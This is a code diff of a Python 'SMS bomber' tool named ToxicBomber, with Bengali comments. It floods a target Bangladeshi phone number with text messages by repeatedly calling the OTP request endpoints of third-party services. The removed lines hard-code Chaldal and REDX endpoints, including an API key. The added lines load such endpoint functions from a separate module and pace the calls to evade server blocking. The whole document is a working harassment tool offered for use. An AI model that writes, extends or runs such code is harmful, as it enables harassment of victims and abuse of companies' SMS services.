@@ -1,74 +1,110 @@
-import requests
-import time
-import os
+#########################################
+# ToxicBomber (Updated)
+# A Bangladeshi SMS Bomber Tool
+# Author: ToxicNoob Inc.
+# Edited for: Custom Integration
+#########################################
 
-def clear():
-    os.system('clear')
+import time
+import requests
+import sys
+import os
+import shutil
+import json
+
+# স্ক্রিন সাইজ নির্ধারণ
+columns = shutil.get_terminal_size().columns
+
+def psb(z, end="\n"):
+    for e in z + end:
+        sys.stdout.write(e)
+        sys.stdout.flush()
+        time.sleep(0.01)
+
+# লোগো ডিজাইন
+def logo():
+    os.system("clear")
+    print("\033[94m┌────────────────────────────────────────┐".center(columns+5))
+    print("\033[94m│     \033[92m▀▛▘     ▗    ▛▀▖       ▌        \033[94m   │".center(columns+15))
+    print("\033[94m│     \033[92m ▌▞▀▖▚▗▘▄ ▞▀▖▙▄▘▞▀▖▛▚▀▖▛▀▖▞▀▖▙▀▖\033[94m   │".center(columns+15))
+    print("\033[94m│     \033[92m ▌▌ ▌▗▚ ▐ ▌ ▖▌ ▌▌ ▌▌▐ ▌▌ ▌▛▀ ▌  \033[94m   │".center(columns+15))
+    print("\033[94m│     \033[92m ▘▝▀ ▘ ▘▀▘▝▀ ▀▀ ▝▀ ▘▝ ▘▀▀ ▝▀▘▘  \033[94m   │".center(columns+15))
+    print("\033[94m└────────────────────────────────────────┘".center(columns+5))
+
+# ব্যানার ইনফরমেশন
+def banner(number, amount):
+    print("\033[95m-" * (columns))
+    print(f"\033[92mTarget  : \033[37m0{number}".center(columns + 10))
+    print(f"\033[92mAmount  : \033[37m{amount}".center(columns + 10))
+    print("\033[92mProcess : \033[37mStarted via System API".center(columns + 10))
+    print("\033[92mNote    : \033[37mPress Ctrl + C To Stop".center(columns + 10))
+    print("\033[95m-" * (columns))
+    print("\n")
+
+def check_sent(sent, amount, number):
+    current_time = time.strftime("%I:%M:%S")
+    print(f"\r\033[92m    [\033[94m {current_time} \033[92m] Message Sent : \033[94m[\033[37m{sent}\033[94m]", end="")
+    
+    if sent >= amount:
+        psb("\n\n\033[92m    [\033[37m*\033[92m] Bombing Finished!")
+        psb(f"\033[92m    [\033[37m*\033[92m] Target : \033[37m0{number}")
+        print("\033[92m[\033[93m★\033[92m] Thanks For Using This Tool \033[92m[\033[93m★\033[92m]".center(columns + 30))
+        return True
+    return False
 
 def main():
-    clear()
-    print("========================================")
-    print("      BD ULTIMATE SMS BOMBER v4.2       ")
-    print("========================================")
+    logo()
     
-    target = input("Enter Target Number (01XXXXXXXXX): ")
+    # এপিআই ডাটা লোড করা
     try:
-        limit = int(input("How many SMS to send?: "))
-    except ValueError:
-        limit = 2
+        from more.data import RUNNABLE_ITEMS
+        import more.data as api_data
+    except ImportError:
+        print("\n\033[91m [!] Error: 'more/data.py' ফাইলটি খুঁজে পাওয়া যায়নি।")
+        return
 
-    # নাম্বার ফরম্যাট ঠিক করা
-    redx_target = "88" + target if not target.startswith("88") else target
-    # চালডালের জন্য নাম্বার ফরম্যাট (উদা: +88019...)
-    chaldal_target = "+88" + target if not target.startswith("+88") else target
+    # ইনপুট গ্রহণ
+    number = input("\n    \033[92m[\033[37m*\033[92m] \033[37mEnter Target (Without +88):> ")
+    if len(number) > 10:
+        number = number[-10:]
+    
+    amount = input("    \033[92m[\033[37m*\033[92m] \033[37mEnter Amount:> ")
+    try:
+        amount = int(amount)
+    except:
+        amount = 10
 
-    # আপডেট করা এপিআই লিস্ট
-    api_list = [
-        {
-            "name": "Chaldal New",
-            "method": "POST",
-            "url": "https://chaldal.com/yolk/api-v4/Auth/RequestOtpVerificationWithApiKey?apiKey=0cAFcWeA7DXgfDnqfebh6bRwtZbO6ow2BEUGlFowlgw13RashprLXUz0y7BDEdkpebwpy3lr8TGkMZ_UnyERC74Pi0yu7",
-            # চালডাল এখন স্ট্রিং আকারে এবং নির্দিষ্ট কি (Key) তে ডাটা নেয়
-            "data": {"phoneNumber": chaldal_target, "otpType": 1, "deviceName": "Android", "deviceToken": ""}
-        },
-        {
-            "name": "REDX",
-            "method": "GET",
-            "url": f"https://api.redx.com.bd/v4/redx/does-user-exist?phoneNumber={redx_target}"
-        }
-    ]
-
-    headers = {
-        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Mobile Safari/537.36",
-        "Content-Type": "application/json",
-        "Referer": "https://chaldal.com/",
-        "Origin": "https://chaldal.com"
-    }
-
-    print(f"\nBombing started on: {target}\n")
+    logo()
+    banner(number, amount)
 
     sent = 0
-    while sent < limit:
-        for api in api_list:
-            if sent >= limit: break
-            try:
-                if api["method"] == "POST":
-                    response = requests.post(api["url"], json=api["data"], headers=headers, timeout=15)
-                else:
-                    response = requests.get(api["url"], headers=headers, timeout=15)
+    items = RUNNABLE_ITEMS
+    all_funcs = vars(api_data)
 
-                if response.status_code == 200:
-                    sent += 1
-                    print(f"[{sent}] SMS Sent via {api['name']} - Success!")
-                else:
-                    print(f"Failed via {api['name']} - Status: {response.status_code}")
+    # বোম্বিং লুপ
+    while sent < amount:
+        for i in range(1, items + 1):
+            if sent >= amount: break
             
-            except Exception:
-                print(f"Connection Error at {api['name']}. Retrying...")
-
-            time.sleep(4) # ৪ সেকেন্ড বিরতি
-
-    print("\n--- Mission Completed ---")
+            func_name = f"api_{i}"
+            if func_name in all_funcs:
+                try:
+                    # সিস্টেম সার্ভিস কল করা
+                    if all_funcs[func_name](number):
+                        sent += 1
+                        if check_sent(sent, amount, number):
+                            break
+                except:
+                    pass
+            
+            # সার্ভার ব্লক এড়াতে ২ সেকেন্ড বিরতি
+            time.sleep(2)
+        
+        if sent >= amount: break
 
 if __name__ == "__main__":
-    main()
+    # পাইথন ভার্সন চেক
+    if sys.version_info.major == 3 and sys.version_info.minor >= 10:
+        main()
+    else:
+        print("\n\033[91m[!] Please use Python 3.10 or higher!")
